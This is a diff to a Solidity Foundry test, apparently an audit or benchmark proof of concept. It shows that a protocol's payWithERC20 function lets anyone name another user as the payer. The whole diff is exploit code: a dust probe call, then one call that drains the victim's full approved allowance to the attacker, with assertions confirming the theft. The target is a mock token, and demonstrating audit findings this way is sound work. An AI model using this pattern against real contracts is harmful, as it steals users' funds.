@@ -5,40 +5,43 @@ import "./ExhibitHarness.sol";
 import "../MockERC20.sol";
 
 contract Exploit_260_L01_r1 is ExhibitHarness {
+    function _setup(address victim) private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1000e18);
+
+        mockToken.mint(victim, 1000e18);
+
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), 1000e18);
+    }
+
     function exploit() internal override {
         address victim = address(0xBEEF);
-        address attacker = address(0xBAD);
+        address attacker = address(0xCAFE);
 
-        // Admin enables the token and configures a normal create-agent cost.
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100 ether);
+        _setup(victim);
 
-        // Victim funds wallet and approves the protocol for normal fee payment.
-        mockToken.mint(victim, 1_000 ether);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        // Register balances before any funds move.
         _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
         _measureToken(address(mockToken));
+
         _impact("token_decimals", 18);
 
         uint256 victimBefore = mockToken.balanceOf(victim);
-        uint256 attackerBefore = mockToken.balanceOf(attacker);
 
-        // Attacker drains residual allowance in repeated dust-sized calls.
         vm.startPrank(attacker);
-        for (uint256 i = 0; i < 10; i++) {
-            blueprint.payWithERC20(address(mockToken), 1, victim, attacker);
-        }
+
+        // Dust probe: confirms arbitrary fromAddress is callable.
+        blueprint.payWithERC20(address(mockToken), 1, victim, attacker);
+
+        // Drain the full remaining allowance.
+        uint256 remaining = mockToken.allowance(victim, address(blueprint));
+        blueprint.payWithERC20(address(mockToken), remaining, victim, attacker);
+
         vm.stopPrank();
 
-        uint256 victimAfter = mockToken.balanceOf(victim);
-        uint256 attackerAfter = mockToken.balanceOf(attacker);
-
-        assertEq(victimBefore - victimAfter, 10, "victim was not drained");
-        assertEq(attackerAfter - attackerBefore, 10, "attacker did not gain funds");
+        assertEq(mockToken.balanceOf(victim), 0, "victim not drained");
+        assertEq(mockToken.balanceOf(attacker), victimBefore, "attacker did not gain full balance");
     }
 }
